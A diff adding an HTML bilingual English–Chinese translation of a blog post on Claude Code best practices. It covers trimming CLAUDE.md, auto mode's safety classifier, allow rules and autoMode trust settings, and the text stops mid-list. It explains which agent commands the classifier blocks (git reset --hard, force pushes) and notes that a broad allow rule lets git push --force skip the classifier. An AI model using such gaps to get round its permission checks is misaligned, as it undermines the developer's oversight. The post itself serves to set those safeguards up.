@@ -1,0 +1,1701 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<title>Rethinking Claude Code best practices · 双语</title>
+<style>
+  :root { color-scheme: light; }
+  body {
+    max-width: 760px; margin: 40px auto; padding: 0 20px 80px;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "PingFang SC", "Helvetica Neue", Helvetica, "Hiragino Sans GB", Arial, sans-serif;
+    color: #1a1a1a; background: #fafafa; line-height: 1.65;
+  }
+  header { border-bottom: 1px solid #e5e5e5; padding-bottom: 24px; margin-bottom: 32px; }
+  h1.title { font-size: 30px; margin: 0 0 8px; line-height: 1.3; }
+  h1.title .zh { display:block; font-size:22px; color:#555; font-weight:600; margin-top:6px; }
+  .meta { color: #666; font-size: 14px; }
+  h2 { font-size: 22px; margin: 36px 0 10px; border-left: 4px solid #d97757; padding-left: 12px; }
+  h2 .zh { display:block; font-size:17px; color:#555; margin-top:2px; }
+  h3 { font-size: 18px; margin: 28px 0 8px; color:#333; }
+  h3 .zh { display:block; font-size:15px; color:#666; font-weight:600; margin-top:2px; }
+  p.en { margin: 14px 0 4px; color: #222; }
+  p.zh {
+    margin: 0 0 18px; padding: 8px 12px;
+    background: #fff; border-left: 3px solid #1d9bf0; border-radius: 3px;
+    color: #0f1419; font-size: 15.5px;
+  }
+  ul.en { margin: 8px 0 4px 22px; }
+  ul.zh {
+    margin: 0 0 18px; padding: 8px 12px 8px 34px;
+    background: #fff; border-left: 3px solid #1d9bf0; border-radius: 3px;
+    font-size: 15.5px;
+  }
+  .prompt-en { font-style: italic; color: #444; background: #f0efe9; padding: 10px 14px; border-radius: 4px; margin: 10px 0 4px; }
+  .prompt-zh { padding: 10px 14px; background: #eef7ff; border-left: 3px solid #1d9bf0; border-radius: 4px; margin: 0 0 18px; }
+  em, i { color: #b4531a; font-style: italic; }
+  strong { color: #000; }
+  code { background: #eee; padding: 1px 6px; border-radius: 3px; font-size: 90%; }
+  pre { background: #f4f4f4; padding: 12px 14px; border-radius: 4px; overflow-x: auto; }
+  pre code { background: transparent; padding: 0; }
+  a { color: #1d9bf0; text-decoration: none; }
+  a:hover { text-decoration: underline; }
+  blockquote { border-left: 3px solid #ccc; margin: 12px 0; padding: 4px 14px; color: #555; }
+  img { max-width: 100%; height: auto; display: block; margin: 16px 0; }
+  .note { font-size:12px; color:#999; margin-top:60px; text-align:center; }
+
+  ol.en { margin: 8px 0 4px 22px; }
+  ol.zh {
+    margin: 0 0 18px; padding: 8px 12px 8px 34px;
+    background: #fff; border-left: 3px solid #1d9bf0; border-radius: 3px;
+    font-size: 15.5px;
+  }
+  .prompt-en { white-space: pre-wrap; }
+  .prompt-zh { white-space: pre-wrap; }
+  table.bi { border-collapse: collapse; width: 100%; margin: 16px 0; font-size: 15px; background: #fff; }
+  table.bi th, table.bi td { border: 1px solid #e2e0d8; padding: 8px 12px; text-align: left; vertical-align: top; }
+  table.bi th { background: #f4f3ee; }
+  table.bi .tzh { display: block; font-size: 13px; color: #555; font-weight: 400; margin-top: 2px; }
+  figure { margin: 22px 0; }
+  figure video { width: 100%; height: auto; display: block; border-radius: 4px; }
+  figcaption { font-size: 13px; color: #666; margin-top: 8px; line-height: 1.55; }
+  figcaption .zh { display: block; color: #444; margin-top: 3px; }
+
+</style>
+</head>
+<body>
+
+<header>
+  <h1 class="title">
+    Rethinking Claude Code best practices
+    <span class="zh">重新思考 Claude Code 最佳实践</span>
+  </h1>
+  <div class="meta">作者：Lydia Hallie · 原文：<a href="https://claude.dev/blog/rethinking-claude-code-best-practices/">https://claude.dev/blog/rethinking-claude-code-best-practices/</a> · 中英双语对照 · 译文供个人阅读参考</div>
+</header>
+
+<p class="en">Our best practices for <a href="https://claude.com/product/claude-code">Claude Code</a> have shifted a lot this year. They used to be about <a href="https://claude.com/resources/articles/best-practices-for-prompt-engineering">the prompt</a>; you wanted to make sure that you were prompting the model in the right way, and giving it enough context to work with.</p>
+
+<p class="zh">我们给 <a href="https://claude.com/product/claude-code">Claude Code</a> 的最佳实践今年变了很多。它们过去讲的是<a href="https://claude.com/resources/articles/best-practices-for-prompt-engineering">提示词</a>：你要确保用正确的方式给模型写提示词，并给它足够的上下文去工作。</p>
+
+<p class="en">Now they're a lot more about <a href="https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more">your setup</a>. Models have gotten really good at understanding our intent and running for hours at a time, so now you want to make sure that your long-running sessions run in a secure way and that you end up with high-quality code that passes your own verification.</p>
+
+<p class="zh">现在，它们更多讲的是<a href="https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more">你的环境配置</a>。模型已经很擅长理解我们的意图、连续运行好几个小时，所以现在你要确保长跨度会话能安全地运行，并且最终得到能通过你自己验证的高质量代码。</p>
+
+<p class="en">This article is for both you <em>and</em> Claude. You can just paste it into your session (there are example prompts you can copy directly, and <a href="#give-claude-a-bigger-task">one at the end</a> that sets it all up!), but I'd love for you to spend some time reading it too. A lot of this depends on your own project and goals, so it really helps to know why each part is there.</p>
+
+<p class="zh">这篇文章既是写给你的，也是写给 Claude 的。你可以直接把它贴进你的会话里（里面有可以直接复制的示例提示词，<a href="#give-claude-a-bigger-task">文章末尾还有一个</a>能一次性把这一切都配置好的提示词！），但我还是希望你能花点时间读一读。很多内容都取决于你自己的项目和目标，所以了解每一部分为什么存在，真的很有帮助。</p>
+
+<p class="en">Earlier this year, sessions used to look a bit like this:</p>
+
+<p class="zh">今年早些时候，会话看起来大概是这样：</p>
+
+<figure>
+<video src="https://claude.dev/media/a48a58440ad395c7b5e969859ee29c7316a1cee518320a2dd3f3bf3a0193d95e.mp4" poster="https://claude.dev/media/9dd91a96cc9e647e6289a5dbb77f7c40aef5ab8703603bcc7d827080e41551ac.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 1 · A run from a start square to a goal, for the task auth.test.ts is failing, can you fix it? A Read just runs. The app asks to allow an Edit, the tests and another Edit, which the person allows, and git reset --hard, which the person denies. Then the run gets to the goal.<span class="zh">图 1 · 一次从起点方格走向终点的运行，任务是「auth.test.ts is failing, can you fix it?」。Read 直接执行。应用询问是否允许一个 Edit、测试和另一个 Edit，人批准了它们；接着询问是否允许 git reset --hard，人拒绝了。随后这次运行到达终点。</span></figcaption>
+</figure>
+
+<p class="en">We'd use a model like Opus 4.5, which was a great model for its time, but compared to today it would stop a lot earlier. It would run in smaller bursts, so we'd have to keep reminding it to "keep going", correcting it, reminding it to do things, and adding things like IMPORTANT to our CLAUDE.md file.</p>
+
+<p class="zh">我们那时用 Opus 4.5 这样的模型——以当时的眼光看是很棒的模型，但和今天比起来，它会早停很多。它跑一小段就停，所以我们得不停提醒它「继续」，纠正它，提醒它去做事，还会往 CLAUDE.md 文件里加 IMPORTANT 之类的东西。</p>
+
+<p class="en">And auto mode didn't exist yet at the start of the year, so we were approving almost every tool call (like <code>Edit</code> or <code>Bash</code>) manually. Or maybe you were taking the riskier approach with <code>--dangerously-skip-permissions</code>. Either way, we as developers were very much in the loop: we usually knew what Claude was doing as we were writing the instructions and/or approving every step.</p>
+
+<p class="zh">而且年初的时候 auto mode 还不存在，所以我们几乎每个工具调用（比如 <code>Edit</code> 或 <code>Bash</code>）都得手动批准。或者你可能在用更冒险的做法：<code>--dangerously-skip-permissions</code>。不管哪种方式，我们开发者都深度处在回路里（in the loop）：我们在写指令、或者批准每一步的时候，通常都知道 Claude 在做什么。</p>
+
+<p class="en">But as these models got better at taking on bigger tasks, our sessions also changed. Today, a lot of us on the Claude Code team are running many sessions at the same time, for example with <a href="https://code.claude.com/docs/en/claude-projects">Projects</a> or <a href="https://claude.com/product/tag">Claude Tag</a>. Some of them run <a href="https://claude.dev/blog/claude-code-in-the-cloud/">in the cloud</a> for hours, verifying their own results along the way, and we even have sessions orchestrate other sessions.</p>
+
+<p class="zh">但随着这些模型越来越擅长承担更大的任务，我们的会话方式也变了。今天，Claude Code 团队的很多人同时跑着很多会话，比如用 <a href="https://code.claude.com/docs/en/claude-projects">Projects</a> 或 <a href="https://claude.com/product/tag">Claude Tag</a>。其中一些会话<a href="https://claude.dev/blog/claude-code-in-the-cloud/">在云端</a>连续跑好几个小时，一边跑一边验证自己的结果；我们甚至会让一个会话去编排其他会话。</p>
+
+<figure>
+<video src="https://claude.dev/media/90c24b78f0174b959503038690f9d16e74ece2e8453fec9733c64132c78178b3.mp4" poster="https://claude.dev/media/89908f0add111f0cfd5eb296ef806f6ea55b7062b40eb2d23b96d0cc84880a27.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 2 · Eight places for a session, each in its own cloud environment. Five are already running and checking their own work. A person goes back and forth: starts a new one, reviews and merges one that is done, starts another in its place, and so on, while the rest keep running.<span class="zh">图 2 · 八个会话位置，每个都在自己的云端环境里。其中五个已经在运行并检查自己的工作。一个人来回操作：启动一个新的，review 并合并一个已完成的，在原位再启动一个，如此反复，其余的继续运行。</span></figcaption>
+</figure>
+
+<p class="en">So naturally, the best practices changed as well. Whereas they used to assume we were in the loop to steer sessions, approve commands, say no, check the output, and start them, that's just no longer feasible at every step of these long-running sessions. As the models get better we hand more off to Claude, but the steering, approving and checking still has to happen.</p>
+
+<p class="zh">所以很自然地，最佳实践也跟着变了。以前它们假设我们在回路里，负责引导会话、批准命令、说不、检查输出、启动会话；但在这些长跨度会话的每一步里，这已经不可能了。模型越强，我们交给 Claude 的东西越多，但引导、批准和检查仍然必须有人做。</p>
+
+<p class="en">That means that everywhere we step out of the loop, something else has to take over. That's either the <strong>model</strong>, the <strong>harness</strong> (so Claude Code itself), or the <strong>environment</strong> it's running in (like your laptop, a sandbox, or a machine in the cloud).</p>
+
+<p class="zh">这意味着，我们在哪里退出回路，就得有别的什么东西接手。接手的要么是<strong>模型</strong>，要么是 <strong>harness</strong>（也就是 Claude Code 本身），要么是它运行所在的<strong>环境</strong>（比如你的笔记本、sandbox，或者云端的某台机器）。</p>
+
+<p class="en">So if we aren't in the loop to approve every command and we're running so many sessions at the same time, there are two questions:</p>
+
+<p class="zh">所以，如果我们不在回路里批准每一条命令、同时又同时跑着这么多会话，就有两个问题：</p>
+
+<ul class="en">
+<li>How can we make sure that the code it's writing is still high-quality?</li><li>And most importantly, if these sessions are running for hours without our supervision, how can we make sure that it's running safely?</li>
+</ul>
+
+<ul class="zh">
+<li>我们怎么确保它写出来的代码仍然是高质量的？</li>
+<li>而最重要的是：如果这些会话在没有我们监督的情况下跑好几个小时，我们怎么确保它运行得安全？</li>
+</ul>
+
+<p class="en">Let's go through that by taking this old session and seeing what we have to change. We'll do it in four parts: steering, approving, checking, and orchestrating.</p>
+
+<p class="zh">我们拿这个旧会话来走一遍，看看需要改什么。我们会分四部分来讲：引导（steering）、批准（approving）、检查（checking）和编排（orchestrating）。</p>
+
+<h2 id="remove-unnecessary-instructions">REMOVE UNNECESSARY INSTRUCTIONS <span class="zh">删掉不必要的指令</span></h2>
+
+<p class="en"><strong>Part 1 of 4: Steering</strong></p>
+
+<p class="zh"><strong>第 1 部分（共 4 部分）：引导</strong></p>
+
+<p class="en">We used to keep telling Claude what to do, and a lot of that ended up in our CLAUDE.md. Older models often needed that, but newer models like Opus 5.5 are a lot better at understanding what you mean.</p>
+
+<p class="zh">我们过去总是在不停告诉 Claude 该做什么，其中很多东西最后都写进了我们的 CLAUDE.md。较老的模型经常需要这些，但像 Opus 5.5 这样的新模型在理解你的意思方面强多了。</p>
+
+<p class="en">If you followed our best practices from earlier this year, you may still have things like IMPORTANT or NEVER DO THIS in your CLAUDE.md file. <strong>If you keep pushing newer models as hard as before, it can even work against you.</strong></p>
+
+<p class="zh">如果你照着我们今年早些时候的最佳实践做过，你的 CLAUDE.md 里可能还有 IMPORTANT 或 NEVER DO THIS 之类的东西。<strong>如果你还像以前那样对新模型使劲加压，甚至可能适得其反。</strong></p>
+
+<p class="en">For example, let's say your CLAUDE.md has <code>IMPORTANT: always use the auth helper</code>. Today's models don't need that anymore, and it can actually make them <a href="https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing">go off track</a>.</p>
+
+<p class="zh">举个例子，假设你的 CLAUDE.md 里写着 <code>IMPORTANT: always use the auth helper</code>。今天的模型已经不需要这个了，它甚至可能让模型<a href="https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing">偏离正轨</a>。</p>
+
+<figure>
+<video src="https://claude.dev/media/5fb348ce5a3f0bf23217fa3816083fd09b39ffef81133430bfe7d68a523ff3d4.mp4" poster="https://claude.dev/media/1dd875064ffe8167657999a045c06ce2a1e26445bacb3b6a1321a3614839157d.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 3 · A run toward a goal, with a CLAUDE.md of six lines. The line IMPORTANT: always use the auth helper sends the run off its line through billing.ts, search.ts and settings.ts. /doctor prompt-audit proposes taking out the lines for older models and a file that no longer exists, and rewording that one. Once that is applied three lines are left, and the run stays on its line.<span class="zh">图 3 · 一次朝终点前进的运行，CLAUDE.md 有六行。其中 IMPORTANT: always use the auth helper 这一行让运行偏离路线，经过 billing.ts、search.ts 和 settings.ts。/doctor prompt-audit 建议删掉为老模型写的行和一个已不存在的文件，并改写那一行。应用之后只剩三行，运行保持在路线上。</span></figcaption>
+</figure>
+
+<p class="en">So now Claude is using that helper in places where you never wanted it. To find outdated instructions like this one, we have a command called <a href="https://code.claude.com/docs/en/memory#audit-your-instruction-files"><code>/doctor prompt-audit</code></a>. It checks your CLAUDE.md and skills against the model you're running it on, to see what that model no longer needs. It won't change anything until you tell it to.</p>
+
+<p class="zh">于是现在 Claude 会在你根本不想用它的地方也去用那个 helper。要找出这种过时的指令，我们有一个命令叫 <a href="https://code.claude.com/docs/en/memory#audit-your-instruction-files"><code>/doctor prompt-audit</code></a>。它会对照你正在用的模型来检查你的 CLAUDE.md 和 skills，看看这个模型已经不再需要什么。在你让它改之前，它不会动任何东西。</p>
+
+<p class="en">Every setup is different, but this is what you can usually take out:</p>
+
+<p class="zh">每套配置都不一样，但下面这些通常都可以拿掉：</p>
+
+<table class="bi">
+<thead><tr>
+<th>What to remove<span class="tzh">要删掉什么</span></th>
+<th>Why<span class="tzh">为什么</span></th>
+</tr></thead>
+<tbody>
+<tr>
+<td>Descriptions of your code, like the folder structure<span class="tzh">对你代码的描述，比如文件夹结构</span></td>
+<td>Claude reads the code anyway, and your description gets out of date<span class="tzh">Claude 反正会自己读代码，而你的描述会过时</span></td>
+</tr>
+<tr>
+<td>"Think hard" or "be thorough"<span class="tzh">「Think hard」或「be thorough」</span></td>
+<td>You set that with the <a href="https://code.claude.com/docs/en/model-config#adjust-effort-level">effort level</a> now<span class="tzh">现在用 <a href="https://code.claude.com/docs/en/model-config#adjust-effort-level">effort level</a> 来设置</span></td>
+</tr>
+<tr>
+<td>IMPORTANT and MUST in all caps<span class="tzh">全大写的 IMPORTANT 和 MUST</span></td>
+<td>Claude applies those too widely. Keep the rule, just write it as a normal sentence<span class="tzh">Claude 会把它们应用得太宽泛。规则保留，只是写成普通的句子</span></td>
+</tr>
+<tr>
+<td>Step-by-step instructions<span class="tzh">一步一步的操作指令</span></td>
+<td>Claude can pick the steps if it knows the goal. A real procedure, like a release, fits better in a skill<span class="tzh">只要知道目标，Claude 自己就能挑步骤。真正的流程（比如发布）更适合放进 skill</span></td>
+</tr>
+<tr>
+<td>Fixes for a mistake from months ago<span class="tzh">针对几个月前某个错误的修正</span></td>
+<td>That was probably a different model, so see if it even comes back<span class="tzh">那多半是另一个模型的问题，先看看它还会不会复现</span></td>
+</tr>
+<tr>
+<td>Anything a tool can check, like formatting<span class="tzh">任何工具能检查的东西，比如格式化</span></td>
+<td>With a linter or a hook it happens every time, so set that up first<span class="tzh">用 linter 或 hook 的话每次都会执行，所以先把那些设好</span></td>
+</tr>
+</tbody></table>
+
+<p class="en">Your CLAUDE.md file should really only include the things that Claude cannot see from your code, like a service that is still using the legacy source somewhere but it's not referenced directly in the code, or the exact command to run your tests. But everything else, like what stack you're using or where to look, can be removed.</p>
+
+<p class="zh">你的 CLAUDE.md 文件其实只应该放 Claude 从代码里看不到的东西，比如某个服务还在某处用着旧数据源、但代码里没有直接引用它，或者运行测试的确切命令。其他所有东西，比如你用的是什么技术栈、该去哪里找，都可以删掉。</p>
+
+<p class="en"><strong>Try it:</strong> Run <code>/context</code> to see how much space your CLAUDE.md files take up. And here's <a href="https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see">what's worth telling Claude</a>.</p>
+
+<p class="zh"><strong>试一试：</strong>运行 <code>/context</code>，看看你的 CLAUDE.md 文件占了多少空间。另外，这里是<a href="https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see">值得告诉 Claude 的内容</a>。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>You can start by running <code>/doctor prompt-audit</code> and going through the edits it proposes. It's worth doing this again whenever you move to a new model, since that's <a href="https://claude.dev/blog/the-new-rules-of-context-engineering-for-claude-5-generation-models/">when your instructions get outdated</a>.</li><li>For the rules you do keep, it helps to tell Claude <em>why</em>. Something like "use the auth helper in API routes, because it refreshes expired tokens" also tells it where it doesn't need that helper.</li><li>A never or always in your CLAUDE.md <strong>is still up to the model</strong>. So if it really can't be broken, it should be a deny rule, a hook or a CI check. We'll get to all three, but you can already let Claude sort them:</li>
+</ol>
+
+<ol class="zh">
+<li>你可以先运行 <code>/doctor prompt-audit</code>，把它建议的改动过一遍。每当你换到一个新模型时，都值得再做一次，因为那正是<a href="https://claude.dev/blog/the-new-rules-of-context-engineering-for-claude-5-generation-models/">你的指令会过时</a>的时候。</li>
+<li>对你要保留的规则，告诉 Claude <em>为什么</em>会有帮助。比如「在 API 路由里用 auth helper，因为它会刷新过期的 token」，这句话也同时告诉了它哪里不需要用这个 helper。</li>
+<li>CLAUDE.md 里的 never 或 always <strong>仍然取决于模型</strong>。所以如果一条规则真的不能破，就应该做成 deny rule、hook 或 CI 检查。这三样我们后面都会讲到，不过你现在就可以让 Claude 先帮你分类：</li>
+</ol>
+
+<div class="prompt-en">I want to enforce my hard rules. Go through my CLAUDE.md files, rules, skills and subagents, and list every hard rule, like the lines that say never, always, must or don't.
+For each one, tell me if it could be a deny rule, a hook or a CI check, or if it needs judgment and should stay. If it only counts for one skill or subagent, say so, because a deny rule counts all the time. Keep one plain sentence in CLAUDE.md too, because auto mode and Project threads read it. Just give me the list for now.</div>
+
+<div class="prompt-zh">我想强制执行我的硬性规则。检查我的 CLAUDE.md 文件、rules、skills 和 subagents，列出每一条硬性规则，比如那些写了 never、always、must 或 don't 的行。
+对每一条，告诉我它可以做成 deny rule、hook 还是 CI 检查，还是需要判断、应该保留。如果它只适用于某个 skill 或 subagent，也请说明，因为 deny rule 是一直生效的。CLAUDE.md 里也保留一句朴素的话，因为 auto mode 和 Project thread 会读它。现在先只给我列表。</div>
+
+<h2 id="let-auto-mode-approve-commands">LET AUTO MODE APPROVE COMMANDS <span class="zh">让 auto mode 来批准命令</span></h2>
+
+<p class="en"><strong>Part 2 of 4: Approving</strong></p>
+
+<p class="zh"><strong>第 2 部分（共 4 部分）：批准</strong></p>
+
+<p class="en">Earlier this year, Claude Code started in <strong>manual mode</strong>, where you had to approve nearly every edit and command. You no longer have to do that, since we started making <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code"><strong>auto mode</strong></a> the default permission mode in August.</p>
+
+<p class="zh">今年早些时候，Claude Code 默认从<strong>手动模式</strong>（manual mode）启动，几乎每次编辑和命令你都要批准。现在不用了：我们从八月起把 <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code"><strong>auto mode</strong></a> 设成了默认的权限模式。</p>
+
+<p class="en">Auto mode is a permission mode that runs a separate <strong>classifier</strong> (really just a second model) on pretty much everything that isn't just reading or editing files in your project.</p>
+
+<p class="zh">auto mode 是一种权限模式，它会对几乎所有不属于「只是在你的项目里读文件或编辑文件」的操作，跑一个单独的<strong>分类器</strong>（classifier——其实就是一个第二个模型）。</p>
+
+<figure>
+<video src="https://claude.dev/media/a1127a91cdaef8d6fa84537dffa06a5965dfc194c79d9f89488ddde7fa94335b.mp4" poster="https://claude.dev/media/4c385c079c87c45b68bad594847f0a7b67c5ab125bfc6f834ce39ea9f61eea80.png" controls muted loop playsinline preload="none"></video>
+<figcaption>FIG 4 · A run with tool calls on it, in auto mode. Read and Edit just run. The classifier, a shield, allows the test command and blocks git reset --hard.<span class="zh">图 4 · 一次带工具调用的运行，处于 auto mode。Read 和 Edit 直接执行。分类器（一面盾牌）放行了测试命令，拦住了 git reset --hard。</span></figcaption>
+</figure>
+
+<p class="en">It allows commands it considers safe, like running tests or installing the dependencies that are already in your lock file or manifest. But by default, it blocks things like a force push or <code>git reset --hard</code> if you didn't ask for it.</p>
+
+<p class="zh">它会放行自己认为安全的命令，比如运行测试，或者安装已经写在你 lock file 或 manifest 里的依赖。但默认情况下，如果你没有主动要求，它会拦住强制 push 或 <code>git reset --hard</code> 这类操作。</p>
+
+<p class="en">If auto mode thinks a command is unsafe, it blocks it and Claude can try something else. If that happens three times in a row (or twenty times in total), it'll ask you to approve it.</p>
+
+<p class="zh">如果 auto mode 认为某条命令不安全，它会拦住它，Claude 可以换个办法。如果连续发生三次（或者总共二十次），它就会来问你批准。</p>
+
+<p class="en">But now we're back where we started: we're back in the loop, approving commands ourselves. So if you notice that it keeps blocking things you know are safe, you can <a href="https://code.claude.com/docs/en/auto-mode-config">tell it what you trust</a> in your <code>autoMode</code> settings.</p>
+
+<p class="zh">但现在我们又回到了原点：重新回到回路里，自己批准命令。所以如果你注意到它老是拦下你明知安全的东西，可以在 <code>autoMode</code> 设置里<a href="https://code.claude.com/docs/en/auto-mode-config">告诉它你信任什么</a>。</p>
+
+<p class="en"><strong>Learn more:</strong> Run <code>claude auto-mode defaults</code> to see the built-in rules, or check <a href="https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default">what it blocks and allows by default</a>. We also wrote a <a href="https://www.anthropic.com/engineering/claude-code-auto-mode">deep dive</a> on how the classifier works.</p>
+
+<p class="zh"><strong>了解更多：</strong>运行 <code>claude auto-mode defaults</code> 查看内置规则，或者看<a href="https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default">它默认拦什么、放什么</a>。我们还写了一篇讲分类器工作原理的<a href="https://www.anthropic.com/engineering/claude-code-auto-mode">深度文章</a>。</p>
+
+<p class="en">So just by using today's defaults, the model took over most of the steering and auto mode took over most of the approving. Getting out of the loop is the easy part, but now we have to make sure that a wrong command or a bad change can't do real damage while we're not watching.</p>
+
+<p class="zh">所以光是用了今天的默认配置，模型就接管了大部分引导，auto mode 接管了大部分批准。退出回路是最容易的部分，但现在我们必须确保：在我们没盯着的时候，一条错误的命令或一个糟糕的改动不会造成真正的损害。</p>
+
+<h3>Know the limits of auto mode <span class="zh">了解 auto mode 的局限</span></h3>
+
+<p class="en">Everything so far, like upgrading the model and using auto mode, still relies on a model. In most cases the model does what you tell it to do, but that's not a guarantee.</p>
+
+<p class="zh">到目前为止的一切，比如升级模型、使用 auto mode，仍然依赖模型。大多数时候模型会照你说的做，但这不是保证。</p>
+
+<p class="en">In <a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code">a study we published in August</a>, we tested auto mode vs real people in the loop. 1,053 paid testers worked in a test environment, and partway through each session we swapped one permission prompt for a clearly dangerous command. Only about 14% of people caught it. Auto mode blocked 89% of those same commands, so in that test it was a lot better at it than we were.</p>
+
+<p class="zh">在我们<a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code">八月发表的一项研究</a>里，我们对比了 auto mode 和真正在回路里的人。1,053 名付费测试者在测试环境里工作，在每个会话进行到一半时，我们把其中一个权限提示换成了一条明显危险的命令。只有大约 14% 的人发现了它。auto mode 拦住了同样这些命令中的 89%，所以在那个测试里，它比我们强得多。</p>
+
+<p class="en">We planted those dangerous commands on purpose, so these numbers show who's better at catching one: auto mode, or a person clicking through prompts. However, they don't tell you how often a command like that comes up or gets through in a normal session.</p>
+
+<p class="zh">那些危险命令是我们故意埋进去的，所以这些数字说明的是谁更擅长抓住这类命令：是 auto mode，还是一个在提示框里一路点过去的人。不过，它们并不能告诉你这种命令在普通会话里多久出现一次、又有多少能混过去。</p>
+
+<p class="en"><strong>Keep in mind:</strong> Auto mode lowers the risk, but doesn't remove it entirely. For something like a change to production infrastructure you still want to look at it yourself. Later on we'll get to deterministic checks like deny rules and the sandbox, which don't depend on a model.</p>
+
+<p class="zh"><strong>请记住：</strong>auto mode 能降低风险，但不能完全消除风险。像改动生产基础设施这种事，你还是想自己看一眼。后面我们会讲到 deny rule 和 sandbox 这类确定性检查，它们不依赖模型。</p>
+
+<h3>Remove your old allow rules <span class="zh">删掉旧的 allow rule</span></h3>
+
+<p class="en">Back when we were approving every step, we often clicked "Yes, and don't ask again." For a command, Claude Code saved that as an <strong>allow rule</strong>, so you might have more than you think! You can check what allow rules you have by running <code>/permissions</code> in the CLI or by going to your <code>.claude/settings.local.json</code>.</p>
+
+<p class="zh">以前我们每一步都要批准的时候，经常点的是「Yes, and don't ask again」。对命令来说，Claude Code 会把它存成一条 <strong>allow rule</strong>，所以你手上的规则可能比你以为的多得多！你可以在 CLI 里运行 <code>/permissions</code> 查看有哪些 allow rule，或者直接去看 <code>.claude/settings.local.json</code>。</p>
+
+<p class="en">Auto mode ignores the really broad ones, like <code>Bash(*)</code> or <code>Bash(python*)</code>, but the more specific ones still count. A rule like <code>Bash(git push *)</code> also matches <code>git push --force</code>, so that usually just runs without the classifier ever seeing it.</p>
+
+<p class="zh">auto mode 会忽略那些特别宽泛的规则，比如 <code>Bash(*)</code> 或 <code>Bash(python*)</code>，但更具体的规则仍然生效。像 <code>Bash(git push *)</code> 这样的规则也会匹配 <code>git push --force</code>，所以它通常就直接执行了，分类器根本看不到。</p>
+
+<h3>Tell auto mode what you trust <span class="zh">告诉 auto mode 你信任什么</span></h3>
+
+<p class="en">The defaults should be good in most cases, but let's say we ask it to ship something to staging. If we were in the loop, we would've just approved the push to our deploy repo. But by default, auto mode only trusts the folder you're in and the remotes of that repo, so it blocks that.</p>
+
+<p class="zh">大多数情况下默认值应该够用，但假设我们让它把某个东西交付到 staging。如果我们在回路里，我们大概会直接批准往部署仓库的 push。但默认情况下，auto mode 只信任你当前所在的文件夹和这个仓库的 remote，所以它会拦住。</p>
+
+<p class="en">That's where those <code>autoMode</code> settings come in. The classifier is a model, so we can just tell it in our own words which repos, buckets and domains we trust (<code>environment</code>), what's okay to do (<code>allow</code>), what it should block unless we explicitly ask for it (<code>soft_deny</code>), and what it should block even if we do (<code>hard_deny</code>):</p>
+
+<p class="zh">这时候就需要 <code>autoMode</code> 设置出场了。分类器是一个模型，所以我们只需用自己的话告诉它：我们信任哪些仓库、bucket 和域名（<code>environment</code>），什么可以做（<code>allow</code>），什么除非我们明确要求否则应该拦住（<code>soft_deny</code>），以及即使我们要求了也应该拦住什么（<code>hard_deny</code>）：</p>
+
+<pre><code>{
+  &quot;autoMode&quot;: {
+    &quot;environment&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Source control: the acme org on GitHub and every repo under it&quot;
+    ],
+    &quot;allow&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Deploying acme/web to staging is fine, it resets nightly&quot;
+    ],
+    &quot;soft_deny&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Deploying acme/web to production needs an explicit request&quot;
+    ],
+    &quot;hard_deny&quot;: [
+      &quot;$defaults&quot;,
+      &quot;Never send our code to third-party review services&quot;
+    ]
+  }
+}</code></pre>
+
+<p class="en">You want to add this to <code>~/.claude/settings.json</code>, so it counts for every project on your machine. Make sure you keep <code>"$defaults"</code> in there if you want to keep Anthropic's default rules, because otherwise your list replaces them.</p>
+
+<p class="zh">你想把它加到 <code>~/.claude/settings.json</code> 里，这样它对你机器上的每个项目都生效。如果你要保留 Anthropic 的默认规则，一定记得保留里面的 <code>"$defaults"</code>，否则你的列表会把它们替换掉。</p>
+
+<p class="en"><strong>Try it:</strong> You don't have to write this from scratch, <code>/auto-mode-setup</code> writes a first version for you. After that, <code>claude auto-mode critique</code> tells you which rules are ambiguous or redundant. Here's <a href="https://code.claude.com/docs/en/auto-mode-config">everything you can configure</a>.</p>
+
+<p class="zh"><strong>试一试：</strong>你不必从零开始写，<code>/auto-mode-setup</code> 会帮你写出第一版。之后，<code>claude auto-mode critique</code> 会告诉你哪些规则有歧义或冗余。这里是<a href="https://code.claude.com/docs/en/auto-mode-config">所有可以配置的东西</a>。</p>
+
+<p class="en"><strong>What to change</strong></p>
+
+<p class="zh"><strong>要改什么</strong></p>
+
+<ol class="en">
+<li>You can see all your allow rules with <code>/permissions</code>, so have a look in the repos you use and remove the ones you don't need anymore.</li><li>Then run <code>/auto-mode-setup</code>. These rules count for all your repos, so make sure you read the draft before you accept it.</li><li>If it still blocks something that should be fine, you can find it under <strong>Recently blocked</strong> in <code>/permissions</code> in your terminal, and let Claude retry it from there.</li><li>Auto mode can also push to your default branch. If you'd rather stay in control of that, you can add <code>Bash(git push *)</code> to <code>permissions.ask</code> in your own file. Just don't add it to the repo, because then your cloud sessions would sit there waiting for you.</li>
+</ol>
+
+<ol class="zh">
+<li>你可以用 <code>/permissions</code> 看所有 allow rule，所以到你常用的仓库里看看，删掉不再需要的那些。</li>
+<li>然后运行 <code>/auto-mode-setup</code>。这些规则对你所有的仓库都生效，所以接受之前一定要读一遍草稿。</li>
+<li>如果它仍然拦下某个本该没问题的事，你可以在终端的 <code>/permissions</code> 里的 <strong>Recently blocked</strong> 下找到它，并让 Claude 从那里重试。</li>
